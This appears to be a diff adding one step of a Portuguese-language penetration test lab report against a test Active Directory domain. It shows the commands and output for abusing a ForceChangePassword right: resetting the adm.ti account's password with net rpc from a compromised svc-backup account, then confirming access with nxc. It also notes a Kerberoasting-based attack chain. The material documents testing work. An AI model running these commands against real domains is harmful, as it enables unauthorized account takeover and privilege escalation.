@@ -1,0 +1,23 @@
+AT-03 — Abuso de ACL: reposicao da password da adm.ti
+Kali -> DC01 (192.168.64.10), usando as credenciais da svc-backup (membro de Suporte-TI)
+Janela de tempo (WET = UTC): 2026-11-29 14:12:19 -> 14:12:23
+
+Direito abusado (VULN-002):
+  O grupo Suporte-TI tem ForceChangePassword sobre a adm.ti.
+  Esse direito permite REPOR a password da adm.ti SEM conhecer a antiga.
+
+Passo 1 — repor a password da adm.ti, autenticado como svc-backup:
+  $ net rpc password "adm.ti" '********' \
+      -U 'ribeira.test/svc-backup%********' -S dc01.ribeira.test
+  (sem qualquer saida = sucesso)
+
+Passo 2 — confirmar o controlo, autenticando como adm.ti:
+  $ nxc smb dc01.ribeira.test -u adm.ti -p '********'
+  SMB  192.168.64.10  445  DC01  [+] ribeira.test\adm.ti   <- autentica com a password definida pelo atacante
+
+Observacoes:
+  - Sem (Pwn3d!): a adm.ti nao e administradora local no DC01.
+  - A adm.ti pertence a Admins-TI (admin de TI); o alcance real confirma-se na WS01 (AT-05/AT-06).
+
+Resultado: a conta adm.ti passa a estar sob controlo do atacante.
+Encadeamento: ana.teste -> (Kerberoasting) svc-backup -> (ForceChangePassword) adm.ti.
